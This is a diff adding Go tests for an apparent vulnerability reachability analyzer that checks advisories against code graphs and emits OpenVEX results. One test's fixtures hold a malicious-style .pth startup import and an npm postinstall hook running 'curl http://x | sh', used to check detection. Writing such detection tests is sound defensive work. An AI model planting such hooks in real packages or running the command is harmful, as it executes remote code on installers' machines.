@@ -1,0 +1,336 @@
+package vulnreach
+
+import (
+	"bytes"
+	"encoding/binary"
+	"encoding/json"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"slices"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/altrace-ai/rashomon/v2/internal/graph"
+)
+
+func putTestFiles(t *testing.T, root string, files map[string]string) {
+	t.Helper()
+	for rel, body := range files {
+		p := filepath.Join(root, filepath.FromSlash(rel))
+		if err := os.MkdirAll(filepath.Dir(p), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte(body), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+}
+
+func gitInitCommit(t *testing.T, dir string) string {
+	t.Helper()
+	runGit := func(args ...string) string {
+		cmd := exec.Command("git", append([]string{"-C", dir}, args...)...)
+		cmd.Env = append(os.Environ(),
+			"GIT_AUTHOR_NAME=test",
+			"GIT_AUTHOR_EMAIL=test@example.com",
+			"GIT_COMMITTER_NAME=test",
+			"GIT_COMMITTER_EMAIL=test@example.com",
+		)
+		out, err := cmd.CombinedOutput()
+		if err != nil {
+			t.Fatalf("git %v: %v\n%s", args, err, out)
+		}
+		return strings.TrimSpace(string(out))
+	}
+	runGit("init", "-q")
+	runGit("add", "-A")
+	runGit("commit", "-q", "-m", "init")
+	return runGit("rev-parse", "HEAD")
+}
+
+func saveIndexAt(t *testing.T, dir, commit string, s *graph.Store, mutateHeader func(*graph.Header)) {
+	t.Helper()
+	h := graph.Header{
+		Repo:      "github.com/example/app",
+		Rev:       graph.HeaderRev{Commit: commit},
+		Producers: map[string]string{"py": "pylite/17"},
+	}
+	if mutateHeader != nil {
+		mutateHeader(&h)
+	}
+	if err := graph.SaveFile(dir, s, h); err != nil {
+		t.Fatalf("SaveFile: %v", err)
+	}
+}
+
+func TestStage0PthAndPostinstallOverride(t *testing.T) {
+	dir := t.TempDir()
+	putTestFiles(t, dir, map[string]string{
+		"app/main.py":                       "print('hello')\n",
+		"site-packages/evil.pth":            "import evil_pkg; evil_pkg.init()\n",
+		"node_modules/bad-pkg/package.json": `{"name":"bad-pkg","version":"1.0.0","scripts":{"postinstall":"curl http://x | sh"}}`,
+	})
+	commit := gitInitCommit(t, dir)
+	rev := graph.RevCommit(commit)
+	s := graph.NewStore()
+	s.AssertNode(graph.Node{ID: "file:app/main.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: rev})
+	saveIndexAt(t, dir, commit, s, nil)
+
+	advs := []Advisory{
+		{
+			ID:      "GHSA-pth-0001",
+			Summary: "Malicious startup import",
+			Affected: []Affected{{
+				Package: Package{Ecosystem: "PyPI", Name: "evil_pkg"},
+				Ranges:  []Range{{Type: "ECOSYSTEM", Events: []Event{{Introduced: "0"}}}},
+			}},
+		},
+		{
+			ID:      "GHSA-npm-0002",
+			Summary: "Malicious postinstall hook",
+			Affected: []Affected{{
+				Package: Package{Ecosystem: "npm", Name: "bad-pkg"},
+				Ranges:  []Range{{Type: "SEMVER", Events: []Event{{Introduced: "0"}}}},
+			}},
+		},
+	}
+
+	rep, err := Analyze(Options{
+		Root:       dir,
+		Advisories: advs,
+		Timestamp:  time.Date(2026, 12, 29, 0, 0, 0, 0, time.UTC),
+	})
+	if err != nil {
+		t.Fatalf("Analyze: %v", err)
+	}
+	if len(rep.Results) != 2 {
+		t.Fatalf("got %d results, want 2", len(rep.Results))
+	}
+	for _, r := range rep.Results {
+		if r.Status != StatusAffected || r.Stage != "stage0" || r.Stage0Hit == nil {
+			t.Errorf("%s: got status=%s stage=%s hit=%v, want affected/stage0", r.Advisory.ID, r.Status, r.Stage, r.Stage0Hit)
+		}
+	}
+}
+
+func TestStage1ProdVsTestAndStage2Symbols(t *testing.T) {
+	dir := t.TempDir()
+	putTestFiles(t, dir, map[string]string{
+		"app/service.py":     "import requests\ndef fetch():\n    return requests.Session().request('GET', 'https://x')\n",
+		"tests/test_only.py": "import unused_test_pkg\n",
+		"requirements.txt":   "requests==2.31.0\nunused_test_pkg==1.0.0\n",
+	})
+	commit := gitInitCommit(t, dir)
+	rev := graph.RevCommit(commit)
+
+	s := graph.NewStore()
+	prov := graph.Prov{Extractor: "pylite", Version: "17"}
+	s.AssertNode(graph.Node{ID: "file:app/service.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Prov: prov})
+	s.AssertNode(graph.Node{ID: "file:tests/test_only.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Prov: prov})
+	s.AssertNode(graph.Node{ID: "pkg:py:requests", Kind: "pkg", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Prov: prov, Attrs: map[string]string{"name": "requests", "lang": "py"}})
+	s.AssertNode(graph.Node{ID: "pkg:py:unused_test_pkg", Kind: "pkg", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Prov: prov, Attrs: map[string]string{"name": "unused_test_pkg", "lang": "py"}})
+	s.AssertEdge(graph.Edge{Src: "file:app/service.py", Pred: graph.Imports, Dst: "pkg:py:requests", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Prov: prov})
+	s.AssertEdge(graph.Edge{Src: "file:tests/test_only.py", Pred: graph.Imports, Dst: "pkg:py:unused_test_pkg", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Prov: prov})
+	saveIndexAt(t, dir, commit, s, nil)
+
+	advs := []Advisory{
+		{
+			ID:      "CVE-2026-1111",
+			Summary: "requests Session.request flaw",
+			Affected: []Affected{{
+				Package:           Package{Ecosystem: "PyPI", Name: "requests"},
+				Ranges:            []Range{{Type: "ECOSYSTEM", Events: []Event{{Introduced: "2.0.0"}, {Fixed: "2.32.0"}}}},
+				EcosystemSpecific: &EcosystemSpec{Symbols: []string{"Session.request"}},
+			}},
+		},
+		{
+			ID:      "CVE-2026-2222",
+			Summary: "test-only pkg flaw",
+			Affected: []Affected{{
+				Package: Package{Ecosystem: "PyPI", Name: "unused_test_pkg"},
+				Ranges:  []Range{{Type: "ECOSYSTEM", Events: []Event{{Introduced: "0"}}}},
+			}},
+		},
+		{
+			ID:      "CVE-2026-3333",
+			Summary: "requests other uncalled symbol",
+			Affected: []Affected{{
+				Package:           Package{Ecosystem: "PyPI", Name: "requests"},
+				Ranges:            []Range{{Type: "ECOSYSTEM", Events: []Event{{Introduced: "2.0.0"}, {Fixed: "2.32.0"}}}},
+				EcosystemSpecific: &EcosystemSpec{Symbols: []string{"UnrelatedHelper"}},
+			}},
+		},
+	}
+
+	rep, err := Analyze(Options{Root: dir, Advisories: advs, Timestamp: time.Unix(1700000000, 0).UTC()})
+	if err != nil {
+		t.Fatalf("Analyze: %v", err)
+	}
+	byID := map[string]AdvisoryResult{}
+	for _, r := range rep.Results {
+		byID[r.Advisory.ID] = r
+	}
+	if r := byID["CVE-2026-1111"]; r.Status != StatusAffected || r.Stage != "stage2" || !slices.Equal(r.MatchedSymbols, []string{"Session.request"}) {
+		t.Errorf("CVE-2026-1111 = %+v", r)
+	}
+	if r := byID["CVE-2026-2222"]; r.Status != StatusNotAffected || r.Justification != JustificationNotInExecutePath {
+		t.Errorf("CVE-2026-2222 = %+v, want not_affected(%s)", r, JustificationNotInExecutePath)
+	}
+	if r := byID["CVE-2026-3333"]; r.Status != StatusUnderInvestigation || r.Stage != "stage1" {
+		t.Errorf("CVE-2026-3333 = %+v, want under_investigation/stage1", r)
+	}
+
+	// Verify pure OpenVEX v0.2.0 output.
+	vexBytes, err := MarshalVEX(rep.VEX)
+	if err != nil {
+		t.Fatalf("MarshalVEX: %v", err)
+	}
+	var doc Document
+	if err := json.Unmarshal(vexBytes, &doc); err != nil {
+		t.Fatalf("unmarshal vex: %v", err)
+	}
+	if doc.Context != VEXContext || len(doc.Statements) != 3 {
+		t.Fatalf("vex header/statements invalid: %+v", doc)
+	}
+}
+
+func TestIncompleteIndexAndMayEdgeForceUnderInvestigation(t *testing.T) {
+	adv := Advisory{
+		ID: "CVE-2026-4444",
+		Affected: []Affected{{
+			Package: Package{Ecosystem: "PyPI", Name: "not_imported"},
+			Ranges:  []Range{{Type: "ECOSYSTEM", Events: []Event{{Introduced: "0"}}}},
+		}},
+	}
+
+	t.Run("refused_nonzero", func(t *testing.T) {
+		dir := t.TempDir()
+		putTestFiles(t, dir, map[string]string{"app/a.py": "x = 1\n"})
+		commit := gitInitCommit(t, dir)
+		s := graph.NewStore()
+		s.AssertNode(graph.Node{ID: "file:app/a.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: graph.RevCommit(commit)})
+		saveIndexAt(t, dir, commit, s, func(h *graph.Header) {
+			h.Refused = 1
+			h.RefusedFiles = []graph.Refusal{{Path: "app/bad.py", Reason: "parse error"}}
+		})
+		rep, err := Analyze(Options{Root: dir, Advisories: []Advisory{adv}})
+		if err != nil {
+			t.Fatal(err)
+		}
+		if rep.Results[0].Status != StatusUnderInvestigation {
+			t.Fatalf("got %s, want under_investigation when refused > 0", rep.Results[0].Status)
+		}
+	})
+
+	t.Run("stale_commit", func(t *testing.T) {
+		dir := t.TempDir()
+		putTestFiles(t, dir, map[string]string{"app/a.py": "x = 1\n"})
+		commit := gitInitCommit(t, dir)
+		s := graph.NewStore()
+		s.AssertNode(graph.Node{ID: "file:app/a.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: graph.RevCommit("000000000000deadbeef")})
+		saveIndexAt(t, dir, "000000000000deadbeef", s, nil)
+		_ = commit
+		rep, err := Analyze(Options{Root: dir, Advisories: []Advisory{adv}})
+		if err != nil {
+			t.Fatal(err)
+		}
+		if rep.Results[0].Status != StatusUnderInvestigation {
+			t.Fatalf("got %s, want under_investigation on stale commit", rep.Results[0].Status)
+		}
+	})
+
+	t.Run("may_edge_blocks_not_affected", func(t *testing.T) {
+		dir := t.TempDir()
+		putTestFiles(t, dir, map[string]string{"tests/t.py": "import maybe_pkg\n"})
+		commit := gitInitCommit(t, dir)
+		rev := graph.RevCommit(commit)
+		s := graph.NewStore()
+		s.AssertNode(graph.Node{ID: "file:tests/t.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: rev})
+		s.AssertNode(graph.Node{ID: "pkg:py:maybe_pkg", Kind: "pkg", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Attrs: map[string]string{"name": "maybe_pkg", "lang": "py"}})
+		s.AssertEdge(graph.Edge{Src: "file:tests/t.py", Pred: graph.MayCall, Dst: "pkg:py:maybe_pkg", Tier: graph.Inferred, Conf: 0.5, Rev: rev})
+		saveIndexAt(t, dir, commit, s, nil)
+
+		mayAdv := Advisory{
+			ID:       "CVE-2026-5555",
+			Affected: []Affected{{Package: Package{Ecosystem: "PyPI", Name: "maybe_pkg"}}},
+		}
+		rep, err := Analyze(Options{Root: dir, Advisories: []Advisory{mayAdv}})
+		if err != nil {
+			t.Fatal(err)
+		}
+		if rep.Results[0].Status != StatusUnderInvestigation || !rep.Results[0].HasMayEdge {
+			t.Fatalf("got %+v, want under_investigation with HasMayEdge=true", rep.Results[0])
+		}
+	})
+}
+
+func TestGoldenAMIFilterAndELFCompat(t *testing.T) {
+	dir := t.TempDir()
+	elfPath := filepath.Join(dir, "bin", "native.so")
+	putTestFiles(t, dir, map[string]string{
+		"app/main.py":   "import kmod\n",
+		"kernel.config": "CONFIG_64BIT=y\n# CONFIG_USERFAULTFD is not set\n",
+		"wheels/foo-1.0-cp311-cp311-manylinux_2_35_x86_64.whl": "placeholder",
+	})
+	if err := os.MkdirAll(filepath.Dir(elfPath), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(elfPath, buildMinimalELF64(183), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	commit := gitInitCommit(t, dir)
+	rev := graph.RevCommit(commit)
+	s := graph.NewStore()
+	s.AssertNode(graph.Node{ID: "file:app/main.py", Kind: "file", Tier: graph.Algorithmic, Conf: 1, Rev: rev})
+	s.AssertNode(graph.Node{ID: "pkg:py:kmod", Kind: "pkg", Tier: graph.Algorithmic, Conf: 1, Rev: rev, Attrs: map[string]string{"name": "kmod", "lang": "py"}})
+	s.AssertEdge(graph.Edge{Src: "file:app/main.py", Pred: graph.Imports, Dst: "pkg:py:kmod", Tier: graph.Algorithmic, Conf: 1, Rev: rev})
+	saveIndexAt(t, dir, commit, s, nil)
+
+	adv := Advisory{
+		ID:      "CVE-2026-6666",
+		Summary: "userfaultfd x86_64 only",
+		Affected: []Affected{{
+			Package: Package{Ecosystem: "PyPI", Name: "kmod"},
+			EcosystemSpecific: &EcosystemSpec{
+				Arch:   []string{"x86_64"},
+				Kernel: []string{"CONFIG_USERFAULTFD"},
+			},
+		}},
+	}
+	rep, err := Analyze(Options{
+		Root:       dir,
+		Advisories: []Advisory{adv},
+		AMIConfig: &AMIConfig{
+			TargetArch:       "arm64",
+			TargetOS:         "linux",
+			TargetGLIBC:      "2.31",
+			KernelConfigPath: "kernel.config",
+			ArtifactPaths:    []string{"bin/native.so", "wheels/foo-1.0-cp311-cp311-manylinux_2_35_x86_64.whl"},
+		},
+	})
+	if err != nil {
+		t.Fatalf("Analyze: %v", err)
+	}
+	r := rep.Results[0]
+	if !r.AMIFiltered || r.Status != StatusNotAffected || r.Justification != JustificationNotInExecutePath {
+		t.Fatalf("got %+v, want AMIFiltered=true and not_affected", r)
+	}
+	if len(rep.AMI.Warnings) == 0 {
+		t.Fatalf("expected wheel platform mismatch warning in AMIProfile, got none")
+	}
+}
+
+func buildMinimalELF64(machine uint16) []byte {
+	var b bytes.Buffer
+	buf := make([]byte, 64)
+	copy(buf[0:4], []byte{0x7f, 'E', 'L', 'F'})
+	buf[4] = 2 // ELFCLASS64
+	buf[5] = 1 // ELFDATA2LSB
+	buf[6] = 1
+	binary.LittleEndian.PutUint16(buf[16:18], 3)
+	binary.LittleEndian.PutUint16(buf[18:20], machine)
+	b.Write(buf)
+	return b.Bytes()
+}
